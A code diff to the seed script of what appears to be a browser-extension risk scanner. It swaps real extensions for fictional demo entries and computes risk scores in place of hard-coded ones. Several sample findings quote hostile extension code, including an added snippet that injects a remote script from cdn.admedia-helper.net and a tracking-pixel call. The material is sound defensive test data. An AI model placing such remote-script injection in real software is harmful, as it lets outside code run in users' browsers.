@@ -6,6 +6,8 @@ from sqlalchemy.orm import Session
 
 from app.db import SessionLocal, Base, engine
 from app import models
+from app.analysis.risk_engine import calculate_risk_scores
+from app.analysis.recommendation import get_recommendation
 
 # Ensure tables are created
 Base.metadata.create_all(bind=engine)
@@ -48,17 +50,17 @@ def _seed_extensions(db: Session) -> None:
 
     extensions_data = [
         {
-            "extension_id": "cjpalhdlnbpafiamejdnhcphjbkeiagm",
-            "name": "uBlock Origin",
-            "developer": "Raymond Hill (gorhill)",
+            "extension_id": "abababababababababababababababab",
+            "name": "Ad Shield Pro",
+            "developer": "Northwind Labs",
             "current_version": "1.58.0",
             "manifest_version": 3,
-            "store_url": "https://chromewebstore.google.com/detail/cjpalhdlnbpafiamejdnhcphjbkeiagm",
+            "store_url": "https://chromewebstore.google.com/detail/abababababababababababababababab",
             "rating": 4.8,
             "installs": "10,000,000+",
             "last_update": "June 10, 2026",
             "verified": True,
-            "privacy": "https://github.com/gorhill/uBlock/wiki/Privacy-policy",
+            "privacy": "https://northwind.example.com/privacy",
             "permissions": [
                 {"name": "webRequest", "type": "api", "weight": 50},
                 {"name": "webRequestBlocking", "type": "api", "weight": 50},
@@ -67,16 +69,6 @@ def _seed_extensions(db: Session) -> None:
                 {"name": "<all_urls>", "type": "host", "weight": 30},
             ],
             "findings": [],
-            "scores": {
-                "permission_score": 75.0,
-                "code_score": 0.0,
-                "privacy_score": 40.0,
-                "reputation_score": 0.0,
-                "maintenance_score": 0.0,
-                "total_score": 15.2,
-                "classification": "Safe",
-                "recommendation": "Allow",
-            },
         },
         {
             "extension_id": "kkklllmmmnnnooopppaaabbbcccdddee",
@@ -124,17 +116,16 @@ def _seed_extensions(db: Session) -> None:
                     "snippet": "const tracker = new Image(); tracker.src = 'https://facebook.net/tr?id=mock';",
                     "description": "Contains connections or tracking scripts related to known web analytics and telemetry collection domains.",
                 },
+                {
+                    "category": "code",
+                    "rule_id": "remote_script_injection",
+                    "severity": "Critical",
+                    "file_path": "background.js",
+                    "line_number": 7,
+                    "snippet": "const s = document.createElement('script'); s.src = 'http://cdn.admedia-helper.net/inject.js'; document.head.appendChild(s);",
+                    "description": "Dynamic script tag creation or referencing external script URLs at runtime, which can bypass store security reviews.",
+                },
             ],
-            "scores": {
-                "permission_score": 80.0,
-                "code_score": 70.0,
-                "privacy_score": 90.0,
-                "reputation_score": 85.0,
-                "maintenance_score": 60.0,
-                "total_score": 88.5,
-                "classification": "Critical",
-                "recommendation": "Block Enterprise-wide",
-            },
         },
         {
             "extension_id": "hhhiiijjjkkklllmmmnnnooopppaaabb",
@@ -165,44 +156,24 @@ def _seed_extensions(db: Session) -> None:
                     "description": "Accessing browser history APIs while containing web request methods in the same file suggests browser history exfiltration.",
                 }
             ],
-            "scores": {
-                "permission_score": 80.0,
-                "code_score": 35.0,
-                "privacy_score": 90.0,
-                "reputation_score": 65.0,
-                "maintenance_score": 30.0,
-                "total_score": 64.5,
-                "classification": "High",
-                "recommendation": "Uninstall",
-            },
         },
         {
-            "extension_id": "fheoggkfdfchfhoceegbabcajfhgocpl",
-            "name": "Zoom Scheduler",
-            "developer": "Zoom Video Communications",
+            "extension_id": "cdcdcdcdcdcdcdcdcdcdcdcdcdcdcdcd",
+            "name": "Meeting Scheduler",
+            "developer": "Clockwork Apps",
             "current_version": "2.1.32",
             "manifest_version": 3,
-            "store_url": "https://chromewebstore.google.com/detail/fheoggkfdfchfhoceegbabcajfhgocpl",
+            "store_url": "https://chromewebstore.google.com/detail/cdcdcdcdcdcdcdcdcdcdcdcdcdcdcdcd",
             "rating": 4.1,
             "installs": "5,000,000+",
             "last_update": "May 14, 2026",
             "verified": True,
-            "privacy": "https://zoom.us/privacy",
+            "privacy": "https://clockwork.example.com/privacy",
             "permissions": [
                 {"name": "storage", "type": "api", "weight": 5},
                 {"name": "identity", "type": "api", "weight": 15},
             ],
             "findings": [],
-            "scores": {
-                "permission_score": 20.0,
-                "code_score": 0.0,
-                "privacy_score": 0.0,
-                "reputation_score": 0.0,
-                "maintenance_score": 0.0,
-                "total_score": 6.0,
-                "classification": "Safe",
-                "recommendation": "Allow",
-            },
         },
         {
             "extension_id": "aaabbbcccdddeeefffggghhhiiijjjkk",
@@ -232,16 +203,6 @@ def _seed_extensions(db: Session) -> None:
                     "description": "Direct insertion of HTML string markup via innerHTML or document.write() is highly susceptible to Cross-Site Scripting (XSS).",
                 }
             ],
-            "scores": {
-                "permission_score": 20.0,
-                "code_score": 5.0,
-                "privacy_score": 0.0,
-                "reputation_score": 80.0,
-                "maintenance_score": 60.0,
-                "total_score": 25.5,
-                "classification": "Low",
-                "recommendation": "Allow",
-            },
         },
         {
             "extension_id": "bbbaaacccdddeeefffggghhhiiijjjll",
@@ -280,16 +241,6 @@ def _seed_extensions(db: Session) -> None:
                     "description": "Direct insertion of HTML string markup via innerHTML or document.write() is highly susceptible to Cross-Site Scripting (XSS).",
                 },
             ],
-            "scores": {
-                "permission_score": 50.0,
-                "code_score": 30.0,
-                "privacy_score": 60.0,
-                "reputation_score": 50.0,
-                "maintenance_score": 30.0,
-                "total_score": 43.5,
-                "classification": "Medium",
-                "recommendation": "Monitor",
-            },
         },
         {
             "extension_id": "cccaaabbbdddeeefffggghhhiiijjjmm",
@@ -338,16 +289,6 @@ def _seed_extensions(db: Session) -> None:
                     "description": "Large Base64-encoded payload discovered in Javascript. This is commonly used to obfuscate tracking code or security exploits.",
                 },
             ],
-            "scores": {
-                "permission_score": 75.0,
-                "code_score": 50.0,
-                "privacy_score": 90.0,
-                "reputation_score": 70.0,
-                "maintenance_score": 30.0,
-                "total_score": 64.5,
-                "classification": "High",
-                "recommendation": "Uninstall",
-            },
         },
         {
             "extension_id": "dddaaabbbccceeefffggghhhiiijjjnn",
@@ -366,16 +307,6 @@ def _seed_extensions(db: Session) -> None:
                 {"name": "downloads", "type": "api", "weight": 15},
             ],
             "findings": [],
-            "scores": {
-                "permission_score": 20.0,
-                "code_score": 0.0,
-                "privacy_score": 0.0,
-                "reputation_score": 20.0,
-                "maintenance_score": 0.0,
-                "total_score": 9.0,
-                "classification": "Safe",
-                "recommendation": "Allow",
-            },
         },
     ]
 
@@ -448,7 +379,31 @@ def _seed_extensions(db: Session) -> None:
             )
         )
 
-        scores = ext_info["scores"]
+        reputation_for_scoring = {
+            "fetched_successfully": True,
+            "store_rating": ext_info["rating"],
+            "install_count": ext_info["installs"],
+            "last_store_update": ext_info["last_update"],
+            "developer_verified": ext_info["verified"],
+        }
+        scores = calculate_risk_scores(
+            [
+                {
+                    "permission_name": perm["name"],
+                    "type": perm["type"],
+                    "risk_weight": perm["weight"],
+                }
+                for perm in ext_info["permissions"]
+            ],
+            ext_info["findings"],
+            reputation_for_scoring,
+        )
+        recommendation = get_recommendation(
+            scores["classification"],
+            scores["total_score"],
+            False,
+            reputation_for_scoring,
+        )
         db.add(
             models.RiskScore(
                 extension_version_id=ver.id,
@@ -459,14 +414,14 @@ def _seed_extensions(db: Session) -> None:
                 maintenance_score=scores["maintenance_score"],
                 total_score=scores["total_score"],
                 classification=scores["classification"],
-                recommendation=scores["recommendation"],
+                recommendation=recommendation,
                 computed_at=datetime.utcnow(),
             )
         )
         db.commit()
 
-        # One older version for uBlock Origin so the history timeline has two entries.
-        if ext_info["extension_id"] == "cjpalhdlnbpafiamejdnhcphjbkeiagm":
+        # One older version for the ad-blocker demo row so the history timeline has two entries.
+        if ext_info["extension_id"] == "abababababababababababababababab":
             old_manifest = dict(manifest_dict)
             old_manifest["version"] = "1.57.0"
             db.add(
@@ -490,7 +445,7 @@ def _seed_employees(db: Session) -> None:
             "email": "alice.chen@example.com",
             "department": "Engineering",
             "extensions": [
-                "cjpalhdlnbpafiamejdnhcphjbkeiagm",
+                "abababababababababababababababab",
                 "aaabbbcccdddeeefffggghhhiiijjjkk",
                 "dddaaabbbccceeefffggghhhiiijjjnn",
             ],
@@ -508,14 +463,14 @@ def _seed_employees(db: Session) -> None:
             "name": "Priya Nair",
             "email": "priya.nair@example.com",
             "department": "HR",
-            "extensions": ["fheoggkfdfchfhoceegbabcajfhgocpl"],
+            "extensions": ["cdcdcdcdcdcdcdcdcdcdcdcdcdcdcdcd"],
         },
         {
             "name": "Daniel Okafor",
             "email": "daniel.okafor@example.com",
             "department": "Finance",
             "extensions": [
-                "cjpalhdlnbpafiamejdnhcphjbkeiagm",
+                "abababababababababababababababab",
                 "hhhiiijjjkkklllmmmnnnooopppaaabb",
             ],
         },
@@ -524,7 +479,7 @@ def _seed_employees(db: Session) -> None:
             "email": "sofia.rossi@example.com",
             "department": "Security",
             "extensions": [
-                "cjpalhdlnbpafiamejdnhcphjbkeiagm",
+                "abababababababababababababababab",
                 "bbbaaacccdddeeefffggghhhiiijjjll",
             ],
         },
